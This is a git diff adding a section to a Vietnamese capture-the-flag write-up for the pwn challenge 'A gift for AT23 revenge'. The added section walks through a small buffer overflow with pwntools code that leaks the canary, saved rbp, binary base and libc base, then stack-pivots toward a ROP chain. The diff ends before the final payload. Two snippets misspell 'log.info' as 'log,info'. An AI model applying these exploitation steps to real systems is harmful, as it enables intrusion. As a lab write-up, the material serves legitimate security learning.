@@ -1,4 +1,4 @@
-<h1 align="center">TIỆM BIMBIM CỦA HNAIW</h1>
+<img width="597" height="633" alt="image" src="https://github.com/user-attachments/assets/890b63f5-f581-4cf2-a5fb-be14460b26d9" /><h1 align="center">TIỆM BIMBIM CỦA HNAIW</h1>
 
 # Đọc IDA
 <img width="1327" height="677" alt="Screenshot 2026-12-21 175406" src="https://github.com/user-attachments/assets/f3e6e978-4dfc-486d-b829-166ce054942b" />
@@ -765,4 +765,105 @@ p.interactive()
 - Em cũng cần suy nghĩ kỹ và tập trung vào điểm em đang đứng hiện tại để có thể tìm ra hướng tiếp theo 
 
 
+
 <h1 align="center">Bổ sung chall: A gift for AT23 revenge</h1>
+
+# IDA và Xác định bug
+### Hàm main()
+
+<img width="642" height="123" alt="Screenshot 2026-12-27 002301" src="https://github.com/user-attachments/assets/1ed5af0b-6da9-4e78-87bd-11dfe5c35df0" />
+
+- Hàm main() gọi hàm gift()
+
+### Hàm gift()
+
+<img width="597" height="633" alt="Screenshot 2026-12-27 002642" src="https://github.com/user-attachments/assets/c973a593-757d-449c-916a-72d9c89fdbbe" />
+
+- Cũng giống bài A gift for AT23, bài này cũng gặp lỗi Buffer Overflow. Nhưng lần này read chỉ còn cho nhập 42 byte thay vì 64 byte như lần trước. Lần này chỉ tràn ra có 18 byte
+- Tức là nếu ghi đè cả canary và saved-rbp thì chỉ còn dư đúng 2 byte sang saved-rip.
+
+# Lớp bảo vệ
+
+<img width="1253" height="220" alt="Screenshot 2026-12-27 003211" src="https://github.com/user-attachments/assets/6b1ad3c5-0548-43f4-be1d-51f545c3b07f" />
+
+
+# Khai thác
+- Đầu tiên em cứ leak canary trước rồi quay về main.
+
+```py
+### CANARY LEAK
+p.sendafter(b'> ',b'A'*25)
+p.recvuntil(b'A'*25)
+canary = u64(b'\x00' + p.recvn(7))
+log.info("CANARY: " + hex(canary))
+saved_rbp = u64(p.recvn(6) + b'\x00\x00' )
+log.info("STACK LEAK SAVED RBP: " + hex(saved_rbp))
+
+### RETURN TO MAIN
+p.sendafter(b'> ',b'A'*24 + p64(canary) + p64(saved_rbp) + p8(0xa2))
+```
+
+- Sau khi leak được canary thì tiện thể leak được saved-rbp nên em lấy luôn để nếu có dùng thì dùng.
+- Bước tiếp theo em cần leak được libc, nhưng số byte cần nhập tận 56 nhưng em chỉ có 42 byte 
+
+<img width="1888" height="516" alt="Screenshot 2026-12-27 003931" src="https://github.com/user-attachments/assets/c658677b-e0d4-4e34-ac93-fd336e23167d" />
+
+
+- Lúc này em suy nghĩ khá lâu vẫn chưa tìm được cách leak ra libc, nên trước mắt em quyết định leak binary trước rồi tính tiếp.
+
+
+```py
+### LEAK BINARY
+p.sendafter(b'> ', b'A'*40)
+p.recvuntil(b'A'*40)
+binary_leak = u64(p.recvn(6) + b'\x00\x00')
+log.info("BINARY LEAK: " + hex(binary_leak))
+exe.address = binary_leak - 0x12b0
+```
+
+- Sau khi leak được binary, ở lần read tiếp theo em cần return về hàm nào đó.
+- Nếu quay về hàm main như lúc đầu thì cũng không có cách nào để mà leak ra libc cả vì số byte tràn ra không đủ
+- Lúc này em chuyển sang thử khai thác với saved-rbp em leak được
+- Với việc có thể ghi đè được saved-rbp, em có thể pivot stack đến 1 vùng khác, lúc đó buffer cũng bị kéo theo. Vậy nếu em kéo saved-rbp xuống 1 đoạn thì buffer cũng sẽ bị kéo xuống gần hơn với libc
+
+
+
+<img width="483" height="62" alt="Screenshot 2026-12-27 014022" src="https://github.com/user-attachments/assets/ab256ec3-d8cc-4890-a49b-a81e2734649a" />
+
+<img width="1447" height="802" alt="Screenshot 2026-12-27 014001" src="https://github.com/user-attachments/assets/da1eb139-1630-4731-99fb-5780044b1b81" />
+
+- Em sẽ chọn buffer mới ngay phía trên libc 24 byte, để khi nhập đủ buffer và in ra thì sẽ in luôn libc.
+
+### STACK PIVOT
+```py
+### STACK PIVOT
+payload = b'B'*24 + p64(canary) + p64(saved_rbp+0xc0) + p8(0x2d)
+p.sendafter(b'> ', payload)
+```
+
+<img width="947" height="602" alt="Screenshot 2026-12-27 014546" src="https://github.com/user-attachments/assets/e1f343be-4339-4be4-9228-78574a5c5476" />
+
+
+- Em đã tính đúng offset cần nhảy tới, giờ còn lại phải xem có Stack Pivot thành công không
+
+<img width="945" height="262" alt="Screenshot 2026-12-27 014758" src="https://github.com/user-attachments/assets/50faef90-957a-4985-a448-854729c279e4" />
+
+- Ngay tại hàm read, rsi đã trỏ ngay đúng tới buffer mà em mong muốn
+- Giờ chỉ cần ghi đủ 24 byte là leak được libc
+
+### LEAK LIBC
+```py
+### LEAK LIBC
+p.send(b'A'*24)
+p.recvuntil(b'A'*24)
+libc_leak = u64(p.recvn(6) + b'\x00\x00')
+log,info("LIBC LEAK: " + hex(libc_leak))
+libc.address = libc_leak - 0x2a758
+log,info("LIBC BASE: " + hex(libc.address))
+
+```
+
+- Sau khi leak được libc thì em cần tìm cách để tạo shell, với việc ghi đè saved-rip thành chuỗi ROP là không thể vì số byte tràn không đủ.
+- Nhờ việc Pivot Stack sang vùng khác để leak libc, em cũng nảy ra ý tưởng về việc Pivot Stack để nhảy vào đúng chuỗi ROP
+- Cụ thể là thay vì em nhập chuỗi ROP ở saved-rip thì nếu em nhập sẵn luôn chuỗi ROP ở buffer, rồi Pivot tới vị trí mà làm sao cho saved-rip trỏ tới ngay đúng vị trí đầu buffer đang chứa chuỗi ROP.
+
